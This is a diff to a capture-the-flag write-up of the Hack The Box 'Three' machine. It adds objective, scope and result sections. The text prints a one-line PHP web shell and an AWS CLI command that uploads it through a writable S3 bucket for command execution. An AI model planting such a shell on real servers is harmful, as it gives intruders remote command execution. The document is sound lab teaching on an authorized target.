@@ -19,7 +19,13 @@ references:
 
 Three is a Very Easy Hack The Box Starting Point machine. The path combines web and virtual-host enumeration with an S3-compatible storage service. A writable bucket exposes a PHP file through the website, which allows command execution as the web server account and retrieval of the lab flag.
 
-The target address is represented as `<target-ip>`, and the flag is intentionally omitted.
+## Objective
+
+Identify the exposed services, discover the S3 subdomain, inspect the bucket, and use the demonstrated web execution path to retrieve the flag from `/var/www/`.
+
+## Scope and evidence
+
+This write-up documents work against the authorized Hack The Box Starting Point target. The target address is represented as `<target-ip>`, and the flag is intentionally omitted. Screenshots are included in the order the steps occurred; the completion proof is shown first.
 
 ## 1. Scan the target
 
@@ -78,8 +84,9 @@ The bucket contained `images/`, `.htaccess`, and `index.php`. The bucket name ma
 
 To check whether a PHP file uploaded to the bucket would execute through the website, I created a small command endpoint and uploaded it:
 
+<pre><code>printf '%s\n' '&lt;?php system(&#36;_GET[&quot;cmd&quot;]); ?&gt;' &gt; shell.php</code></pre>
+
 ```bash
-printf '%s\n' '<?php system($_GET["cmd"]); ?>' > shell.php
 AWS_ACCESS_KEY_ID=test AWS_SECRET_ACCESS_KEY=test \
   aws --endpoint-url=http://s3.thetoppers.htb s3 cp shell.php s3://thetoppers.htb/shell.php
 ```
@@ -117,3 +124,7 @@ The key issue was the combination of an S3-compatible bucket that accepted uploa
 - In virtual-host enumeration, compare response codes and sizes; an HTTP 404 can still distinguish a candidate host.
 - Use the AWS CLI `--endpoint-url` option when connecting to a non-AWS S3-compatible service.
 - Treat writable web storage as a serious risk when uploaded files can be executed by the web server.
+
+## Result
+
+The Three Starting Point objective was completed successfully. The submitted flag and target address are not reproduced in this write-up.
